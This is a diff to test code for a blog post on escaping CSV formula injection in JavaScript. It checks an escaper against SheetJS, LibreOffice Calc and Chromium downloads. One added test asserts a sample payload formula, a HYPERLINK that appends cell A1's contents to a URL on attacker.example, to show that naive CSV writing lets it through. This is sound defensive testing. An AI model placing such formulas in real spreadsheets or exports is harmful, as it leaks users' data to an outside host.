@@ -2637,7 +2637,7 @@ out += ERR_TESTS
 
 # --- blog/escape-csv-formula-injection-javascript ---
 import html as _html
-_fi_names = ["FI_PROBLEM", "FI_ESCAPE", "FI_CSV", "FI_EXAMPLE", "FI_UNESCAPE", "FI_SHEETJS", "FI_AMOUNT", "FI_LO_CMD"]
+_fi_names = ["FI_PROBLEM", "FI_ESCAPE", "FI_CSV", "FI_EXAMPLE", "FI_UNESCAPE", "FI_SHEETJS", "FI_AMOUNT", "FI_LO_CMD", "FI_PAYLOAD", "FI_DOWNLOAD"]
 _fi_post = open(os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "content/posts/escape-csv-formula-injection-javascript.html")).read()
 _fi_table = []
 for _v, _f, _row in _re.findall(r"<tr class=\"fi\" data-value='([^']*)' data-field='([^']*)'>(.*?)</tr>", _fi_post, _re.S):
@@ -2777,7 +2777,8 @@ ok("fi: csvField rejects what it cannot write", () => {
   for (let i = 0; i < 2000; i++) { seed = (seed * 1103515245 + 12345) % 2147483648; const n = (seed / 2147483648 - 0.5) * 10 ** ((seed % 600) - 300); assert.match(String(n), /^[0-9.e+-]+$/); }
   assert.strictEqual(csvField(1e21), '"1e+21"');
   assert.strictEqual(csvField(-1e-7), '"-1e-7"');
-  assert.strictEqual(toCsv([]), "\r\n");
+  assert.strictEqual(toCsv([]), "");
+  assert.strictEqual(toCsv([[]]), "\r\n");
 });
 ok("fi: SheetJS reads toCsv output back as the same cells, never as formulas", () => {
   const values = [...fiStrings, -5, 0, 12.5, -1e-7, 1e21, null];
@@ -2815,16 +2816,20 @@ ok("fi: LibreOffice Calc reads the CSV as the post says", () => {
     fs.rmSync(dir, { recursive: true, force: true });
     return wb.Sheets[wb.SheetNames[0]];
   };
-  const risky = ["=1+2", "+1+2", "-1+2", "@SUM(1)", "\t=1+2", "'hello", "-5"];
+  const note = new Function(%%FI_PAYLOAD_JSON%% + "\nreturn note;")();
+  const risky = ["=1+2", "+1+2", "-1+2", "@SUM(1)", "\t=1+2", "'hello", "-5", note];
   // Column A: written naively but quoted; column B: written by toCsv; last row: naive and unquoted.
-  const csv = risky.map((t) => '"' + t + '",' + csvField(t)).join("\r\n") + "\r\n=1+2,\r\n";
+  const csv = risky.map((t) => '"' + t.replaceAll('"', '""') + '",' + csvField(t)).join("\r\n") + "\r\n=1+2,\r\n";
   const cell = (s, a) => ({ t: s[a].t, v: s[a].v, f: s[a].f });
   const plain = convert(csv, filter);
   // Evaluate formulas on: a quoted "=1+2" is still a formula showing 3; so is an unquoted one.
   assert.deepStrictEqual(cell(plain, "A1"), { t: "n", v: 3, f: "1+2" });
   assert.deepStrictEqual(cell(plain, "A" + (risky.length + 1)), { t: "n", v: 3, f: "1+2" });
   // In this version only "=" started a formula: + - @ and tab stayed text, "-5" became a number.
-  for (let i = 1; i < risky.length; i++) assert.strictEqual(plain["A" + (i + 1)].f, undefined, risky[i]);
+  for (let i = 1; i < 7; i++) assert.strictEqual(plain["A" + (i + 1)].f, undefined, risky[i]);
+  // The payload: a formula that reads A1 and builds a link from it.
+  assert.match(plain.A8.f, /^HYPERLINK\("https:\/\/attacker\.example\/\?d="&A1,"Details"\)$/);
+  console.log("  payload cell: " + JSON.stringify(cell(plain, "A8")));
   assert.deepStrictEqual(cell(plain, "A7"), { t: "n", v: -5, f: undefined });
   // toCsv output: never a formula, and the added quote is part of the cell text.
   risky.forEach((t, i) => assert.deepStrictEqual(cell(plain, "B" + (i + 1)), { t: "s", v: escapeFormula(t), f: undefined }, t));
@@ -2857,6 +2862,23 @@ ok("fi: same results in Chromium", async () => {
       return [f[0](rows), f[0](rows, ";"), rows[0].map((t) => f[2](f[1](t)))];
     }, [fiSrc, rows]);
     assert.deepStrictEqual(got, [toCsv(rows), toCsv(rows, ";"), fiStrings]);
+  } finally { await browser.close(); }
+});
+ok("fi: downloadCsv saves the exact text in Chromium", async () => {
+  let chromium;
+  try { ({ chromium } = require("playwright")); } catch (e) { if (process.env.CI) throw e; console.log("SKIP fi download (no playwright)"); return; }
+  const browser = await chromium.launch();
+  try {
+    const page = await browser.newPage({ acceptDownloads: true });
+    const rows = [["Name", "Note"], ["Ana", "=1+2"], ["Bo", "Caf\u00e9 \"x\""], ["Cy", -5]];
+    const [download] = await Promise.all([
+      page.waitForEvent("download"),
+      page.evaluate(([src, dl, rows]) => { new Function("rows", src + "\n" + dl)(rows); }, [fiSrc, %%FI_DOWNLOAD_JSON%%, rows]),
+    ]);
+    assert.strictEqual(download.suggestedFilename(), "export.csv");
+    const fs = require("fs");
+    const got = fs.readFileSync(await download.path(), "utf8");
+    assert.strictEqual(got, toCsv(rows));
   } finally { await browser.close(); }
 });
 ok("fi: snippets have no invisible or non-ASCII characters", () => {
